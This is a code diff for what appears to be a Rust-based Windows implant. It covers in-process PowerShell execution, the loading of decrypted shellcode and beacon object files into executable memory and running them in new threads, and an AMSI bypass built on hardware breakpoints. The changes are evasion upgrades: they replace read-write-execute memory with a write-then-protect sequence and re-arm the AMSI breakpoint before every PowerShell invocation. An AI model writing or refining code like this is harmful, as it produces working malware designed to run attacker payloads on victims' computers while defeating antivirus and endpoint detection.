@@ -32,8 +32,8 @@ use windows::Win32::Networking::WinHttp::{
 };
 use windows::Win32::Foundation::CloseHandle;
 use windows::Win32::System::Memory::{
-    VirtualAlloc, VirtualFree, MEM_COMMIT, MEM_RESERVE, MEM_RELEASE,
-    PAGE_EXECUTE_READWRITE,
+    VirtualAlloc, VirtualFree, VirtualProtect, MEM_COMMIT, MEM_RESERVE, MEM_RELEASE,
+    PAGE_READWRITE, PAGE_EXECUTE_READ, PAGE_PROTECTION_FLAGS,
 };
 use windows::Win32::System::Threading::{
     CreateThread, WaitForSingleObject, THREAD_CREATION_FLAGS,
@@ -83,14 +83,15 @@ pub fn run(cmd: &str) -> String {
 // ── In-process PowerShell ─────────────────────────────────────────────────────
 
 fn ps_exec(cmd: &str) -> String {
-    let ps = match PowerShell::new() {
+    let mut ps = match PowerShell::new() {
         Ok(p)  => p,
         Err(e) => return format!("clr init error: {e}"),
     };
 
-    // AMSI is handled at the native level by the amsi_hwbp evasion component
-    // (hardware breakpoint on AmsiScanBuffer — no memory patching, no PS-layer
-    // bypass that AMSI could scan and flag).
+    // Register rearm() as a pre-invoke hook so the hardware breakpoint is
+    // set immediately before Pipeline.Invoke(), not early where CLR work
+    // can clear the debug registers.
+    ps.set_pre_invoke(crate::evasion::rearm);
 
     match ps.execute(cmd) {
         Ok(out) => if out.trim().is_empty() { "OK".to_string() } else { out },
@@ -327,11 +328,16 @@ fn handle_shellcode(arg: &str) -> String {
         Err(e)  => return format!("shellcode: decrypt failed: {e}"),
     };
     unsafe {
-        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if mem.is_null() {
             return "shellcode: alloc failed".to_string();
         }
         std::ptr::copy_nonoverlapping(shellcode.as_ptr(), mem as *mut u8, shellcode.len());
+        let mut old = PAGE_PROTECTION_FLAGS(0);
+        if VirtualProtect(mem, shellcode.len(), PAGE_EXECUTE_READ, &mut old).is_err() {
+            VirtualFree(mem, 0, MEM_RELEASE).ok();
+            return "shellcode: protect failed".to_string();
+        }
         let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
         let _ = CreateThread(None, 0, Some(thread_fn), None, THREAD_CREATION_FLAGS(0), None);
     }
@@ -349,11 +355,16 @@ fn handle_shellcode_inline(arg: &str) -> String {
         Err(e)  => return format!("shellcode_inline: decrypt failed: {e}"),
     };
     unsafe {
-        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        let mem = VirtualAlloc(None, shellcode.len(), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if mem.is_null() {
             return "shellcode_inline: alloc failed".to_string();
         }
         std::ptr::copy_nonoverlapping(shellcode.as_ptr(), mem as *mut u8, shellcode.len());
+        let mut old = PAGE_PROTECTION_FLAGS(0);
+        if VirtualProtect(mem, shellcode.len(), PAGE_EXECUTE_READ, &mut old).is_err() {
+            VirtualFree(mem, 0, MEM_RELEASE).ok();
+            return "shellcode_inline: protect failed".to_string();
+        }
         let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
         let _ = CreateThread(None, 0, Some(thread_fn), None, THREAD_CREATION_FLAGS(0), None);
     }
@@ -382,12 +393,17 @@ fn handle_bof_inline(arg: &str) -> String {
     unsafe {
         let mem = VirtualAlloc(
             None, bundle.len(),
-            MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE,
+            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE,
         );
         if mem.is_null() {
             return "bof: alloc failed".to_string();
         }
         std::ptr::copy_nonoverlapping(bundle.as_ptr(), mem as *mut u8, bundle.len());
+        let mut old = PAGE_PROTECTION_FLAGS(0);
+        if VirtualProtect(mem, bundle.len(), PAGE_EXECUTE_READ, &mut old).is_err() {
+            VirtualFree(mem, 0, MEM_RELEASE).ok();
+            return "bof: protect failed".to_string();
+        }
 
         let entry_ptr = (mem as usize + entry_offset) as *mut c_void;
         let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 =
